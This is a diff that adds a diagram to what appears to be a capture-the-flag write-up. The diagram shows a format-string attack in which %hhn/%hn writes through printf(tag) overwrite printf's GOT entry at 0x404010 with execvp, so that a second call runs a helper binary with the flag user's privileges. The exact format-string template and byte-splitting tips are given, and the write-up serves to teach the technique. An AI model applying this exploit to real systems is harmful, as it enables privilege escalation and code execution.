@@ -61,6 +61,24 @@ byte0:00→60, byte1:01→f0, byte2:c6→ce  (byte3=f7 unchanged)
 Split into byte0 (`%hhn`) + bytes1:2 (`%hn`). Use **positional widths (`%1$Nc`)** — mixing plain `%Nc` with numbered specifiers corrupts glibc's arg indexing and smashes the stack.
 > Hitting the exact `fgets(tag,32)` boundary (31B) breaks the final write → **keep it ≤30B.**
 
+### Diagram — the two `printf(tag)` calls chain into a shell
+
+There is no stack overflow here; the write is through `%n`. Two inputs run each
+round: `tag` (the format string) and `message` (holds the target addresses).
+
+```
+  printf@GOT @ 0x404010 (fixed — No PIE)        message buffer (the %n targets)
+  ┌──────────────────────────────┐             ┌──────────────────────────────────┐
+  │ before:  &printf   (…c60100)  │             │ arg %10$ = p64(0x404010) → GOT     │
+  │ after :  &execvp   (…cef060)  │ ◄───────────│ arg %11$ = p64(0x404011) → GOT+1   │
+  └──────────────────────────────┘  %hhn / %hn  └──────────────────────────────────┘
+        ▲ overwritten by the 1st printf(tag)
+        │   tag = "%1$<b0>c%10$hhn%1$<w-b0>c%11$hn"   (≤30B, positional widths only)
+        │
+        └─ 2nd printf(tag)  ⇒  execvp(tag, …)  ⇒  PATH lookup runs the helper ELF
+                                                   whose filename IS `tag`  (euid=flag04)
+```
+
 ---
 
 ## 5. Exploit (self-contained)
